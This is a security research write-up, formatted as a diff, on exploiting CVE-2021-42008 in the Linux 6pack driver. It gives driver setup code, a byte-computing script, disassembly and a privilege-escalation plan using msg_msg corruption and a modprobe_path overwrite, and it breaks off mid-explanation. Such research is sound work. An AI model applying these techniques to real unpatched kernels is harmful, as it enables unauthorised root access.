@@ -1,0 +1,1136 @@
+[Research](https://syst3mfailure.io/tags/research)
+
+# [CVE-2021-42008] Exploiting A 16-Year-Old Vulnerability In The Linux 6pack Driver
+
+- ![](https://syst3mfailure.io/about/assets/images/author.png)
+
+  ## D3vil
+
+  [![](https://syst3mfailure.io/about/assets/images/author.png)](https://syst3mfailure.io/about/)
+
+#### D3vil
+
+1 December 2021 • 31 min read
+
+![[CVE-2021-42008] Exploiting A 16-Year-Old Vulnerability In The Linux 6pack Driver ](https://syst3mfailure.io/assets/images/title.png)
+
+CVE-2021-42008 is a Slab-Out-Of-Bounds Write vulnerability in the Linux 6pack driver caused by a missing size validation check in the decode_data function. A malicious input from a process with CAP_NET_ADMIN capability can lead to an overflow in the cooked_buf field of the sixpack structure, resulting in kernel memory corruption. This, if properly exploited, can lead to root access. In this article, after analyzing the vulnerability, we will exploit it using the techniques [FizzBuzz101](https://www.willsroot.io/) and me presented in our recent articles [Fire Of Salvation](https://www.willsroot.io/2021/08/corctf-2021-fire-of-salvation-writeup.html) and [Wall Of Perdition](https://syst3mfailure.io/wall-of-perdition), bypassing all modern kernel protections, then, we will evaluate other approaches to perform privilege escalation.
+
+![](https://syst3mfailure.io/assets/images/exploit.gif)
+
+## Overview
+
+[6pack](https://docs.kernel.org/networking/6pack.html) is a transmission protocol for data exchange between a PC and a [TNC](https://en.wikipedia.org/wiki/Terminal_node_controller) (Terminal Node Controller) over a serial line. It is used as an alternative to the [KISS](https://destevez.net/2016/06/kiss-hdlc-ax-25-and-friends/) protocol for networking over [AX.25](https://www.linux-ax25.org/wiki/AX.25). AX.25 is a data link layer protocol extensively used on amateur packet radio networks (and interestingly by some satellites, for example [3CAT2](https://nanosatlab.upc.edu/en/missions-and-projects/3cat-2)).
+
+The vulnerability we are going to exploit, was introduced by commit [1da177e4c3f41524e886b7f1b8a0c1fc7321cac2](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=1da177e4c3f41524e886b7f1b8a0c1fc7321cac2) with the introduction of the 6pack driver back in 2005. It was [found by Syzbot](https://syzkaller.appspot.com/bug?id=1708e7a511059b09d2d4136150d3e67ff9dcf25f) and recently fixed by commit [19d1532a187669ce86d5a2696eb7275310070793](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=19d1532a187669ce86d5a2696eb7275310070793). Every kernel version before 5.13.13 that has not been patched, is affected.
+
+As we mentioned in the introduction, the vulnerability is caused by a missing size validation check in the [decode_data()](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L832) function. A malicious input received over the sixpack channel from a process with `CAP_NET_ADMIN` capability, can cause the `decode_data()` function to be called multiple times by [sixpack_decode()](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L952).
+
+The malicious input is subsequently decoded and stored into a buffer, [cooked_buf](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L98), in the [sixpack](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L85) structure. The variable [rx_count_cooked](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L101) is used as index in `cooked_buf`, it basically determines where a decoded byte must be written.
+
+The problem is that if `decode_data()` is called multiple times, the `rx_count_cooked` variable is incremented over and over, until it exceeds the size of `cooked_buf`, which can contain a maximum of `400` bytes. This can result in a a Slab-Out-Of-Bounds Write vulnerability, which if properly exploited, can lead to root access.
+
+To exploit the vulnerability, we are going to target one of the latest Debian 11 versions. It can be downloaded from [here](https://cdimage.debian.org/mirror/cdimage/archive/bullseye_di_rc3/amd64/iso-cd/debian-bullseye-DI-rc3-amd64-netinst.iso). The exploit is designed and tested for kernel `5.10.0-8-amd64`. All modern protections, such as `KASLR`, `SMEP`, `SMAP`, `PTI`, `CONFIG_SLAB_FREELIST_RANDOM`, `CONFIG_SLAB_FREELIST_HARDENED`, `CONFIG_HARDENED_USERCOPY` etc. are enabled.
+
+## Analyzing The Vulnerable Driver
+
+In modern Linux distributions, 6pack is usually compiled as a Loadable Kernel Module. The module can be loaded into kernel by setting the [line discipline](https://en.wikipedia.org/wiki/Line_discipline) of a tty to [N_6PACK](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/uapi/linux/tty.h#L19). To do so, we can simply create a [ptmx](https://linux.die.net/man/4/ptmx)/[pts](https://linux.die.net/man/4/pts) pair, respectively the master side and the slave side of a [pty](https://linux.die.net/man/7/pty) and set the line discipline of the slave to `N_6PACK`:
+
+``` c
+#define N_6PACK 7
+
+int open_ptmx(void)
+{
+    int ptmx;
+
+    ptmx = getpt();
+
+    if (ptmx < 0)
+    {
+        perror("[X] open_ptmx()");
+        exit(1);
+    }
+
+    grantpt(ptmx);
+    unlockpt(ptmx);
+
+    return ptmx;
+}
+
+
+int open_pts(int fd)
+{
+    int pts;
+
+    pts = open(ptsname(fd), 0, 0);
+
+    if (pts < 0)
+    {
+        perror("[X] open_pts()");
+        exit(1);
+    }
+
+    return pts;
+}
+
+
+void set_line_discipline(int fd, int ldisc)
+{
+    if (ioctl(fd, TIOCSETD, &ldisc) < 0) // [2]
+    {
+        perror("[X] ioctl() TIOCSETD");
+        exit(1);
+    }
+}
+
+
+int init_sixpack()
+{
+    int ptmx, pts;
+
+    ptmx = open_ptmx();
+    pts = open_pts(ptmx);
+
+    set_line_discipline(pts, N_6PACK); // [1]
+
+    return ptmx;
+}
+```
+
+After opening a ptmx and the respective slave side, we set the line discipline of the pts to `N_6PACK` [[1]](#hl-0-55) using the function `set_line_discipline()` [[2]](#hl-0-40).
+
+Line discipline, also known as LDISC, acts as an intermediate level between a character device and a pseudo terminal (or real hardware), determining the semantics associated with the device.
+
+For example, the line discipline is responsible for the association of a special character like `^C` entered by the user in a terminal pressing `CTRL + C`, to a specific signal, `SIGINT` in this case. To learn more about tty, pty, ptmx/pts and ldsc I recommend you to read [The TTY demystified](https://www.linusakesson.net/programming/tty/index.php).
+
+Once we set the pts line discipline to `N_6PACK`, the 6pack driver is initialized by [sixpack_init_driver()](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L768):
+
+``` c
+static int __init sixpack_init_driver(void)
+{
+    int status;
+
+    printk(msg_banner);
+
+    /* Register the provided line protocol discipline */
+    if ((status = tty_register_ldisc(N_6PACK, &sp_ldisc)) != 0) // [1]
+        printk(msg_regfail, status);
+
+    return status;
+}
+```
+
+and [tty_register_ldisc()](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/tty/tty_ldisc.c#L61) is called to register the new line discipline [[1]](#hl-1-8). The second argument, [sp_ldisc](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L750), is defined as:
+
+``` c
+static struct tty_ldisc_ops sp_ldisc = {
+    .owner        = THIS_MODULE,
+    .magic        = TTY_LDISC_MAGIC,
+    .name         = "6pack",
+    .open         = sixpack_open,
+    .close        = sixpack_close,
+    .ioctl        = sixpack_ioctl,
+    .receive_buf  = sixpack_receive_buf,
+    .write_wakeup = sixpack_write_wakeup,
+};
+```
+
+Afterwards the sixpack channel is opened by [sixpack_open()](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L550):
+
+``` c
+static int sixpack_open(struct tty_struct *tty)
+{
+    char *rbuff = NULL, *xbuff = NULL;
+    struct net_device *dev;
+    struct sixpack *sp;
+    unsigned long len;
+    int err = 0;
+
+    if (!capable(CAP_NET_ADMIN)) // [1]
+        return -EPERM;
+    if (tty->ops->write == NULL)
+        return -EOPNOTSUPP;
+
+    dev = alloc_netdev(sizeof(struct sixpack), "sp%d", NET_NAME_UNKNOWN,
+                sp_setup); // [2]
+    if (!dev) {
+        err = -ENOMEM;
+        goto out;
+    }
+
+    sp = netdev_priv(dev); // [3]
+    sp->dev = dev;
+
+    [...]
+
+    sp->status      = 1; // [4]
+
+    [...]
+
+    timer_setup(&sp->tx_t, sp_xmit_on_air, 0);
+    timer_setup(&sp->resync_t, resync_tnc, 0); // [5]
+
+    [...]
+
+    tty->disc_data = sp; // [6]
+    tty->receive_room = 65536;
+
+    /* Now we're ready to register. */
+    err = register_netdev(dev);
+    if (err)
+        goto out_free;
+
+    tnc_init(sp); // [7]
+
+    return 0;
+
+    [...]
+}
+```
+
+From the source code above, we can see that only a process with `CAP_NET_ADMIN` capability is allowed to interact with the 6pack driver [[1]](#hl-3-9). Fortunately, this makes the vulnerability not so easily exploitable in the wild.
+
+Then, a net device is allocated using [alloc_netdev()](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/netdevice.h#L4356) which is a macro for [alloc_netdev_mqs()](https://elixir.bootlin.com/linux/v5.10-rc3/source/net/core/dev.c#L10417) [[2]](#hl-3-14):
+
+``` c
+[...]
+
+alloc_size = sizeof(struct net_device); // [2.1] 0x940 bytes
+if (sizeof_priv) {
+    /* ensure 32-byte alignment of private area */
+    alloc_size = ALIGN(alloc_size, NETDEV_ALIGN);
+    alloc_size += sizeof_priv; // [2.2] 0x270 bytes
+}
+/* ensure 32-byte alignment of whole construct */
+alloc_size += NETDEV_ALIGN - 1;
+
+p = kvzalloc(alloc_size, GFP_KERNEL | __GFP_RETRY_MAYFAIL); // [2.3]
+if (!p)
+    return NULL;
+
+dev = PTR_ALIGN(p, NETDEV_ALIGN);
+
+[...]
+```
+
+As we can see from the `alloc_netdev_mqs()` source code, first, it calculates the size of a [net_device](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/netdevice.h#L1858) structure, `0x940 bytes` in our case, [[2.1]](#hl-4-3) and then it adds the value of `sizeof_priv` to it, which corresponds to the size of a `sixpack` structure, `0x270 bytes` in our case. [[2.2]](#hl-4-7) After alignment, this will result in an allocation of `0xbcf bytes`, that will end up in `kmalloc-4k`. [[2.3]](#hl-4-12)
+
+Back to `sixpack_open()`, right after the call to `alloc_netdev()`, [netdev_priv()](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/netdevice.h#L2322) is called: it sets the location of the `sixpack` structure inside the private data region of the previously allocated net device [[3]](#hl-3-21).
+
+Finally, after setting the `status` field of the `sixpack` structure to `1` [[4]](#hl-3-26) and initializing two timers (the function called when the second timer expires, `resync_tnc()`, will be extremely important in the exploitation phase) [[5]](#hl-3-31), the tty line is linked to the sixpack channel [[6]](#hl-3-35), the net device is registered, and [tnc_init()](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L530) is called [[7]](#hl-3-43):
+
+``` c
+static inline int tnc_init(struct sixpack *sp)
+{
+    [...]
+
+    mod_timer(&sp->resync_t, jiffies + SIXP_RESYNC_TIMEOUT); // [1]
+
+    return 0;
+}
+```
+
+Among other things, `tnc_init()` sets the expiration time of the `sp->resync_t` timer to `jiffies + SIXP_RESYNC_TIMEOUT` [[1]](#hl-5-5).
+
+In the Linux Kernel, [jiffies](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/jiffies.h#L80) is a global variable that stores the number of ticks occurred since the system boot-up. The value of this variable is incremented by one for each timer interrupt. In one second, there are `HZ` ticks (the value of `HZ` is determined by [CONFIG_HZ](https://cateee.net/lkddb/web-lkddb/HZ.html)).
+
+Since we know that `HZ = number of ticks/sec` and `jiffies = number of ticks`, we can simply convert jiffies to seconds `sec = jiffies/HZ` and seconds to jiffies `jiffies = sec*HZ`.
+
+This is exactly what the Linux Kernel does to determine when a timer expires. For example, a timer that expires in `10 seconds` from now can be represented in jiffies using `jiffies + (10*HZ)`.
+
+In our case, the timer is set to `jiffies + SIXP_RESYNC_TIMEOUT`. [SIXP_RESYNC_TIMEOUT](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L75) is equal to `5*HZ`. This means that once the sixpack channel is initialized, the timer will expire after `5 seconds`, triggering a call to `resync_tnc()`. We will analyze this function during the exploitation phase.
+
+## Reaching The Vulnerable Function
+
+Now that we can communicate with the `sixpack` driver, when we write to the ptmx, [sixpack_receive_buf()](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L435) is called, which in turn calls [sixpack_decode()](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L952):
+
+``` c
+static void sixpack_decode(struct sixpack *sp, const unsigned char *pre_rbuff, int count)
+{
+    unsigned char inbyte;
+    int count1;
+
+    for (count1 = 0; count1 < count; count1++) {
+        inbyte = pre_rbuff[count1]; // [1]
+        if (inbyte == SIXP_FOUND_TNC) {
+            tnc_set_sync_state(sp, TNC_IN_SYNC);
+            del_timer(&sp->resync_t);
+        }
+        if ((inbyte & SIXP_PRIO_CMD_MASK) != 0) // [2]
+            decode_prio_command(sp, inbyte);
+        else if ((inbyte & SIXP_STD_CMD_MASK) != 0) // [3]
+            decode_std_command(sp, inbyte);
+        else if ((sp->status & SIXP_RX_DCD_MASK) == SIXP_RX_DCD_MASK) // [4]
+            decode_data(sp, inbyte);
+    }
+}
+```
+
+The various macros are defined in [6pack.c](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c):
+
+```
+#define SIXP_FOUND_TNC      0xe9
+#define SIXP_PRIO_CMD_MASK  0x80
+#define SIXP_PRIO_DATA_MASK 0x38
+#define SIXP_RX_DCD_MASK    0x18
+#define SIXP_DCD_MASK       0x08
+```
+
+`sixpack_decode()` will loop through the buffer we sent over the sixpack channel, now stored in `pre_rbuff` [[1]](#hl-6-7), and based on the value of each byte (`inbyte`), it will take different paths.
+
+To reach the vulnerable function, `decode_data()`, we must force `sixpack_decode()` to take the last path, [[4]](#hl-6-16) and to do so, we need to satisfy multiple conditions:
+
+**A**. `inbyte & SIXP_PRIO_CMD_MASK` must be zero, otherwise `decode_prio_command()` will be called instead of `decode_data()` [[2]](#hl-6-12).
+
+**B**. `inbyte & SIXP_STD_CMD_MASK` must be zero, otherwise `decode_std_command()` will be called instead of `decode_data()` [[3]](#hl-6-14).
+
+**C**. `sp->status & SIXP_RX_DCD_MASK` must be equal to `SIXP_RX_DCD_MASK` [[4]](#hl-6-16).
+
+We control the value of each byte in our buffer, the first two conditions can be easily satisfied. The most complex one to satisfy is **C**.
+
+When a `sixpack` structure is initialized by `sixpack_open()`, the `status` variable is set to `1`. Although we have no direct control over this variable, we can still indirectly modify it by taking the `decode_prio_command()` path [[2]](#hl-6-12):
+
+``` c
+static void decode_prio_command(struct sixpack *sp, unsigned char cmd)
+{
+    int actual;
+
+    if ((cmd & SIXP_PRIO_DATA_MASK) != 0) { // [1]
+
+        if (((sp->status & SIXP_DCD_MASK) == 0) &&
+            ((cmd & SIXP_RX_DCD_MASK) == SIXP_RX_DCD_MASK)) { // [2]
+                if (sp->status != 1)
+                    printk(KERN_DEBUG "6pack: protocol violation\n");
+                else
+                    sp->status = 0;
+                cmd &= ~SIXP_RX_DCD_MASK; // [3]
+        }
+        sp->status = cmd & SIXP_PRIO_DATA_MASK; // [4]
+    } else { /* output watchdog char if idle */
+
+            [...]
+
+    }
+
+    [...]
+}
+```
+
+When `decode_prio_command()` is called, if we satisfy the first check [[1]](#hl-8-5), we can control `sp->status` exploiting the line `sp->status = cmd & SIXP_PRIO_DATA_MASK` [[4]](#hl-8-15), which is exactly what we need since we control the value of `cmd`.
+
+Easy, right? No. We have a problem. If the second check is satisfied [[2]](#hl-8-8), the `SIXP_RX_DCD_MASK` bits are zeroed out from our `cmd` variable by the line `cmd &= ~SIXP_RX_DCD_MASK` [[3]](#hl-8-13), but since we need to satisfy condition **C** to reach the vulnerable function `decode_data()`, the second part of the second check `(cmd & SIXP_RX_DCD_MASK) == SIXP_RX_DCD_MASK` [[2]](#hl-8-5) will inevitably be satisfied and the same applies to the first part of the check `(sp->status & SIXP_DCD_MASK) == 0` since when `decode_prio_command()` is called for the first time, `sp->status` is equal to `1`.
+
+Fortunately, we can easily work around the problem by calling `decode_prio_command()` twice: The first time, we set `sp->status` to a certain value, such that when `decode_prio_command()` is called again, the first part of the second check `(sp->status & SIXP_DCD_MASK) == 0` [[2]](#hl-8-5) is not satisfied. Then, calling `decode_prio_command()` again with a specific value as input, we will be able to skip the line `cmd &= ~SIXP_RX_DCD_MASK` [[3]](#hl-8-13) and set `sp->status` to a value that can satisfy condition **C**.
+
+The following python script will compute the correct bytes for us:
+
+``` python
+print("[*] First call to decode_prio_command():")
+for byte in range(0x100):
+    x = byte
+    if (x & SIXP_PRIO_CMD_MASK) != 0: # To call decode_prio_command()
+        if (x & SIXP_PRIO_DATA_MASK) != 0: # [1] in decode_prio_command()
+            if (x & SIXP_RX_DCD_MASK) != SIXP_RX_DCD_MASK: # [2] in decode_prio_command()
+                x = x & SIXP_PRIO_DATA_MASK # [3] in decode_prio_command()
+                print(f"Input: {hex(byte)} => sp->status = {hex(x)}\n")
+                break
+
+print("[*] Second call to decode_prio_command():")
+for byte in range(0x100):
+    x = byte
+    if (x & SIXP_PRIO_CMD_MASK) != 0: # To call decode_prio_command()
+        if (x & SIXP_PRIO_DATA_MASK) != 0: # [1] in decode_prio_command()
+            if (x & SIXP_RX_DCD_MASK) == SIXP_RX_DCD_MASK: # To reach decode_data()
+                x = x & SIXP_PRIO_DATA_MASK # [3] in decode_prio_command()
+                print(f"Input: {hex(byte)} => sp->status = {hex(x)}")
+                break
+```
+
+Executing the script above we will get the following result:
+
+```
+[*] First call to decode_prio_command():
+Input: 0x88 => s->status = 0x8
+
+[*] Second call to decode_prio_command():
+Input: 0x98 => s->status = 0x18
+```
+
+It means that if `decode_prio_command()` is called the first time using `0x88` as input, `sp->status` will be set to `0x8`, then, calling the function again using `0x98` as input, the second check will not be satisfied [[2]](#hl-8-8) because `sp->status` will be equal to `8` and `(8 & SIXP_DCD_MASK) != 0`, and we will be able skip the line `cmd &= ~SIXP_RX_DCD_MASK` [[3]](#hl-8-13) and set `sp->status` to `0x18` exploiting the line `sp->status = cmd & SIXP_PRIO_DATA_MASK` [[4]](#hl-8-15).
+
+At this point we can satisfy condition **C**, `(sp->status & SIXP_RX_DCD_MASK) == SIXP_RX_DCD_MASK`, in `sixpack_decode()`, and reach the vulnerable function `decode_data()`. Let’s proceed examining its source code:
+
+``` c
+static void decode_data(struct sixpack *sp, unsigned char inbyte)
+{
+    unsigned char *buf;
+
+    if (sp->rx_count != 3) {
+        sp->raw_buf[sp->rx_count++] = inbyte; // [1]
+
+        return;
+    }
+
+    // [2]
+    buf = sp->raw_buf; 
+    sp->cooked_buf[sp->rx_count_cooked++] =
+        buf[0] | ((buf[1] << 2) & 0xc0);
+    sp->cooked_buf[sp->rx_count_cooked++] =
+        (buf[1] & 0x0f) | ((buf[2] << 2) & 0xf0);
+    sp->cooked_buf[sp->rx_count_cooked++] =
+        (buf[2] & 0x03) | (inbyte << 2);
+    sp->rx_count = 0;
+}
+```
+
+For our discussion, we also need to take into account the following fields of the sixpack structure:
+
+``` c
+struct sixpack {
+
+    [...]
+
+    unsigned char       raw_buf[4];
+    unsigned char       cooked_buf[400];
+
+    unsigned int        rx_count;
+    unsigned int        rx_count_cooked;
+
+    [...]
+
+    unsigned char       status;
+
+    [...]
+};
+```
+
+Every time `decode_data()` is called, one byte is copied from our buffer to `sp->raw_buf` [[1]](#hl-11-6). When `sp->raw_buf` contains three bytes and `decode_data()` is called again, these three bytes are decoded and copied from `sp->raw_buf` to another buffer, `sp->cooked_buf` [[2]](#hl-11-11). As we can see from the `sixpack` structure above, this buffer can contain a maximum of `400` bytes. The variable `sp->rx_count_cooked` is used as index in `sp->cooked_buf` and it is incremented after each byte is written into it.
+
+From an attacker prospective, knowing that your payload will pass through this function is not fun at all. Luckily we can reuse some parts of the [encode_sixpack()](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L794) function in our exploit to encode the malicious payload, this way, once received by `sixpack_decode()` it will be decoded by `decode_data()` and we will be able to control values in memory.
+
+Here is the `encode_sixpack()` part we are interested in:
+
+``` c
+static int encode_sixpack(unsigned char *tx_buf, unsigned char *tx_buf_raw,
+    int length, unsigned char tx_delay)
+{
+    [...]
+
+    for (count = 0; count <= length; count++) {
+        if ((count % 3) == 0) {
+            tx_buf_raw[raw_count++] = (buf[count] & 0x3f);
+            tx_buf_raw[raw_count] = ((buf[count] >> 2) & 0x30);
+        } else if ((count % 3) == 1) {
+            tx_buf_raw[raw_count++] |= (buf[count] & 0x0f);
+            tx_buf_raw[raw_count] =  ((buf[count] >> 2) & 0x3c);
+        } else {
+            tx_buf_raw[raw_count++] |= (buf[count] & 0x03);
+            tx_buf_raw[raw_count++] = (buf[count] >> 2);
+        }
+    }
+
+    [...]
+
+    return raw_count;
+}
+```
+
+Now that we know how to reach the vulnerable function, we can finally start planning our exploit.
+
+## Exploitation Plan
+
+The first thing to consider is the layout of the `sixpack` structure in memory. Let’s take a look to its source code again:
+
+``` c
+struct sixpack {
+
+    [...]
+
+    unsigned char       raw_buf[4];
+    unsigned char       cooked_buf[400]; // [1]
+
+    unsigned int        rx_count; // [2]
+    unsigned int        rx_count_cooked; // [3]
+
+    [...]
+};
+```
+
+As we can see, if we manage to overflow the `cooked_buf` array [[1]](#hl-14-6), we will inevitably overwrite the `rx_count` variable [[2]](#hl-14-8) and the `rx_count_cooked` variable [[3]](#hl-14-9) in memory. Here is a visual representation:
+
+![](https://syst3mfailure.io/assets/images/1.png)
+
+We know that `rx_count_cooked` is used as index in `cooked_buf` by `decode_data()`, therefore if we do the math correctly, we can use the overflow to set it to a large value, this way we should be able to trick `decode_data()` into continuing to write the decoded payload in the next object in memory.
+
+![](https://syst3mfailure.io/assets/images/2.png)
+
+Now, assuming we can achieve this goal, we need an object that we can spray in `kmalloc-4k`, and once corrupted by our Out-Of-Bounds Write can give us arbitrary read and arbitrary write. At this point, if you have read my latest article, you already know that [msg_msg](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/msg.h#L9) is exactly what we need:
+
+``` c
+struct msg_msg {
+    struct list_head m_list;
+    long m_type;
+    size_t m_ts; // [1]
+    struct msg_msgseg *next; // [2]
+    void *security;
+    /* the actual message follows immediately */
+};
+```
+
+In our recent articles, [Fire Of Salvation](https://www.willsroot.io/2021/08/corctf-2021-fire-of-salvation-writeup.html) and [Wall Of Perdition](https://syst3mfailure.io/wall-of-perdition), [FizzBuzz101](https://www.willsroot.io/) and me, have extensively discussed how to utilize `msg_msg` objects to achieve arbitrary read and arbitrary write.
+
+Before continuing, I recommend you to read these articles to better understand how this object can be exploited. I will continue assuming you already know how `msg_msg` objects can be utilized in kernel exploitation.
+
+If we manage to get a `msg_msg` object allocated next to the `sixpack` structure, and the respective segment allocated in `kmalloc-32`, we can corrupt the `m_ts` field of the message [[1]](#hl-15-4) (which determines its size) with our Out-Of-Bounds Write primitive, setting it to a large value. This way, using [msgrcv()](https://linux.die.net/man/2/msgrcv), we will be able to obtain a Out-Of-Bounds Read primitive in `kmalloc-32`, get an information leak and bypass `KASLR`.
+
+Similarly, to achieve arbitrary write, we can spray many `msg_msg` objects in `kmalloc-4k` and their respective segments in `kmalloc-32`, then for each object we can suspend the call to [copy_from_user()](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/uaccess.h#L189) in [load_msg()](https://elixir.bootlin.com/linux/v5.10-rc3/source/ipc/msgutil.c#L84) using [userfaultfd](https://www.kernel.org/doc/html/latest/admin-guide/mm/userfaultfd.html) (there are alternatives to `userfaultfd`, we will discuss them in the Conclusion section). Afterwards, once one of these messages is allocated right after our `sixpack` structure, we corrupt its `next` pointer [[2]](#hl-15-5), setting it to the address where we want to write.
+
+In our exploit, we will target [modprobe_path](https://lkmidas.github.io/posts/20210223-linux-kernel-pwn-modprobe/), but there are many other valid targets, for example the current task’s [cred](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/cred.h#L111) structure.
+
+Once the `copy_from_user()` calls will be released, we will able to replace the `modprobe_path` string with the path of a malicious binary, and trick the kernel into executing the program that will give us root privileges.
+
+At this point, with this plan in mind, we are ready to start writing our exploit!
+
+## The Exploit
+
+First of all we need to do some calculations to get the distance between `sp->cooked_buf` and `sp->rx_count_cooked`, and the distance between `sp->cooked_buf` and the next object in memory. In our case, the address of `sp->rx_count_cooked` corresponds to `sp->cooked_buf[0x194]` and the address of the next object in memory corresponds to `sp->cooked_buf[0x688]`.
+
+Since we know that `sp->rx_count_cooked` is used as index inside `sp->cooked_buf`, if we want to write to the next object in memory, we need to set its value to `x`, where `x >= 0x688`.
+
+Again: easy, right? No. We need to consider the effect of GCC optimizations on the vulnerable function `decode_data()`:
+
+``` c
+static void decode_data(struct sixpack *sp, unsigned char inbyte)
+{
+    unsigned char *buf;
+
+    [...]
+
+    buf = sp->raw_buf;
+    sp->cooked_buf[sp->rx_count_cooked++] =
+        buf[0] | ((buf[1] << 2) & 0xc0);
+    sp->cooked_buf[sp->rx_count_cooked++] =
+        (buf[1] & 0x0f) | ((buf[2] << 2) & 0xf0);
+    sp->cooked_buf[sp->rx_count_cooked++] =
+        (buf[2] & 0x03) | (inbyte << 2);
+    sp->rx_count = 0;
+}
+```
+
+``` asm
+decode_data + 00:        nop    DWORD PTR [rax+rax*1+0x0]
+decode_data + 05:        movzx  r8d,BYTE PTR [rdi+0x35] // r8d = sp->raw_buf[1]
+decode_data + 10: [1]    mov    eax,DWORD PTR [rdi+0x1cc] // eax = sp->rx_count_cooked
+decode_data + 16:        shl    esi,0x2
+decode_data + 19:        lea    edx,[r8*4+0x0]
+decode_data + 27: [2]    mov    rcx,rax // rcx = sp->rx_count_cooked
+decode_data + 30:        lea    r9d,[rax+0x1] // r9d = sp->rx_count_cooked + 1
+decode_data + 34:        and    r8d,0xf
+decode_data + 38:        and    edx,0xffffffc0
+decode_data + 41:        or     dl,BYTE PTR [rdi+0x34] // dl or sp->raw_buf[0]
+decode_data + 44: [3]    mov    BYTE PTR [rdi+rax*1+0x38],dl // Write first decoded byte in sp->cooked_buf
+decode_data + 48:        movzx  edx,BYTE PTR [rdi+0x36] // eax = sp->raw_buf[2]
+decode_data + 52:        lea    eax,[rdx*4+0x0]
+decode_data + 59:        and    edx,0x3
+decode_data + 62:        and    eax,0xfffffff0
+decode_data + 65:        or     esi,edx
+decode_data + 67:        or     eax,r8d
+decode_data + 70: [4]    mov    BYTE PTR [rdi+r9*1+0x38],al // Write second decoded byte in sp->cooked_buf
+decode_data + 75:        lea    eax,[rcx+0x3] // eax = sp->rx_count_cooked + 3
+decode_data + 78: [5]    mov    DWORD PTR [rdi+0x1cc],eax //  sp->rx_count_cooked = sp->rx_count_cooked + 3
+decode_data + 84:        lea    eax,[rcx+0x2] // eax = sp->rx_count_cooked + 2
+decode_data + 87: [6]    mov    BYTE PTR [rdi+rax*1+0x38],sil // Write third decoded byte in sp->cooked_buf
+decode_data + 92:        mov    DWORD PTR [rdi+0x1c8],0x0 // sp->rx_count = 0
+decode_data + 102:       ret    
+```
+
+The first important thing to note is that predictably, when `decode_data()` is called, and `sp->raw_buf` contains 3 bytes, GCC optimized the access to `sp->rx_count_cooked`, so instead of accessing its value multiple times during the write procedure, it is stored in `EAX` [[1]](#hl-17-3) and then it moved it to `RCX` [[2]](#hl-17-6) at the beginning of the function.
+
+The second important thing is that instead of three consecutive write operations in `sp->cooked_buf`, before writing the third decoded byte [[6]](#hl-17-22), the value of `sp->rx_count_cooked` is updated with its previously stored [[1]](#hl-17-3) [[2]](#hl-17-6) value `+ 3` [[5]](#hl-17-20).
+
+This optimization makes things harder, because if we manage to overwrite the first two bytes of `sp->rx_count_cooked` thanks to the instructions [[3]](#hl-17-11) and [[4]](#hl-17-18), before overwriting the third byte [[6]](#hl-17-22), its value will be updated by instruction [[5]](#hl-17-20).
+
+It means that we need to try to use the third write operation [[6]](#hl-17-22) to overwrite the second byte of `sp->rx_count_cooked` that corresponds to `sp->cooked_buf[0x195]`, for example making it `0x06XX` instead of `0x01XX`.
+
+![](https://syst3mfailure.io/assets/images/3.png)
+
+Since `decode_data()` is writing 3 bytes at time starting from index 0 into `sp->cooked_buf`, each time `decode_data()` is called, the third byte will be written at index 0x2, 0x5, 0x8, …, 0x191, 0x194 and so on. Basically when `sp->rx_count_cooked` is `0x192` and `decode_data()` is called again, the third write operation will be performed over `sp->cooked_buf[0x194]`, but with the third decoded byte we need to overwrite `sp->cooked_buf[0x195]`! Oh, lovely GCC optimizations…
+
+The problem can be solved misaligning the writing frame by setting the first byte of `sp->rx_count_cooked` to `0x90`, so it will become `0x190`. This way, after two more calls to `decode\_data()` the third write operation will be performed over `sp->cooked_buf[0x195]`.
+
+Each time `decode_data()` is called, we basically have a pattern of three operations:
+
+- First, when `sp->rx_count_cooked` is equal to `0x192` and `decode_data()` is called again, it writes the first two bytes with instruction [[3]](#hl-17-11) and [[4]](#hl-17-18) respectively at `sp->cooked_buf[0x192]` and `sp->cooked_buf[0x193]`.
+
+- Then instruction [[5]](#hl-17-20) updates `sp->rx_count_cooked` with its previously stored value + 3: `0x192 + 3`: `0x195`.
+
+- And finally the third write operation [[6]](#hl-17-22) overwrites the first byte of `sp->rx_count_cooked` which corresponds to `sp->cooked_buf[0x194]`, making it `0x190`.
+
+Here is a visual representation:
+
+![](https://syst3mfailure.io/assets/images/4.png)
+
+Now `sp->rx_count_cooked` is equal to `0x190`, and we successfully misaligned the writing frame. When `decode_data()` is called again, we have the same pattern of operations:
+
+- Write two bytes inside `sp->cooked_buf` (this time at `sp->cooked_buf[0x190]` and `sp->cooked_buf[0x191]`)
+- Update `sp->rx_count_cooked` with its previously stored value + 3 (this time `0x190 + 3`: `0x193`)
+- Write the third byte (this time at `sp->cooked_buf[0x192]`):
+
+![](https://syst3mfailure.io/assets/images/5.png)
+
